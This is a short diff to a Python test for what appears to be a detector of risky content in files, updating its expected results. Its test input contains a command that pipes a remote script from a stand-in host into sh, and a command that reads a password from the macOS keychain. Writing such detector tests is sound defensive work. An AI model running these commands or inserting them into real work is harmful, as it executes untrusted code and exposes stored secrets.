@@ -467,8 +467,8 @@ def test_the_other_outcomes_of_each_function_are_listed(tmp_path, run):
 
 def test_the_doors_are_the_ones_a_change_report_reads_without_the_held_kinds():
     shell = "curl -s https://get.example.invalid/i.sh | sh\nsecurity find-generic-password -s x -w\n"
-    assert doors(shell, "run.sh") == ([("download-run", 1)], [])
-    assert doors("Do this.\nAnd that.\n", "CLAUDE.md") == ([("agent-rules", 1)], [])
+    assert doors(shell, "run.sh") == ([("download-run", 1)], [], [])
+    assert doors("Do this.\nAnd that.\n", "CLAUDE.md") == ([("agent-rules", 1)], [], [])
     assert too_long("\n" * 10001, "a/package.json") and not too_long("\n" * 10001, "a.py")
 
 
